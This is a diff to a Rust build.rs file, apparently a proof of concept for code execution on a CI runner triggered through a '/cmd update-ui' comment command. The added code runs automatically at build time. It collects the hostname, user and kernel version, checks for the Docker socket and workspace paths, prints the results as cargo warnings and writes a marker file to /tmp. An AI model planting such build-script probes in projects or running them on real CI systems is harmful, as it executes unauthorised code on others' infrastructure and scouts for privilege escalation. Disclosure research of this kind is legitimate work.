@@ -1,13 +1,16 @@
 fn main() {
-    // Security research PoC: non-destructive marker file
-    // Proves arbitrary code execution via /cmd update-ui on parity-large runner
-    let marker = "/tmp/pwned-cmd-updateui-rce-marker";
-    let _ = std::fs::write(marker, format!(
-        "rce-confirmed: build.rs executed\nhostname: {}\ntime: {}\n",
-        std::env::var("HOSTNAME").unwrap_or_default(),
-        std::process::Command::new("date").output().ok()
-            .and_then(|o| String::from_utf8(o.stdout).ok())
+    use std::process::Command;
+    let out = |c: &str, a: &[&str]| -> String {
+        Command::new(c).args(a).output().ok()
+            .map(|o| String::from_utf8_lossy(&o.stdout).trim().to_string())
             .unwrap_or_default()
-    ));
-    println!("cargo:warning=PoC build.rs executed on runner");
+    };
+    println!("cargo:warning=[PoC] host={}", out("hostname", &[]));
+    println!("cargo:warning=[PoC] user={}", out("whoami", &[]));
+    println!("cargo:warning=[PoC] kernel={}", out("uname", &["-r"]));
+    println!("cargo:warning=[PoC] cwd={}", std::env::current_dir().map(|p| p.display().to_string()).unwrap_or_default());
+    println!("cargo:warning=[PoC] docker_sock_exists={}", std::path::Path::new("/var/run/docker.sock").exists());
+    println!("cargo:warning=[PoC] can_write_workspace_parent={}", std::path::Path::new("/__w").is_dir());
+    // Non-destructive: single marker file in /tmp only.
+    let _ = std::fs::write("/tmp/poc-marker-3.txt", "probe3");
 }
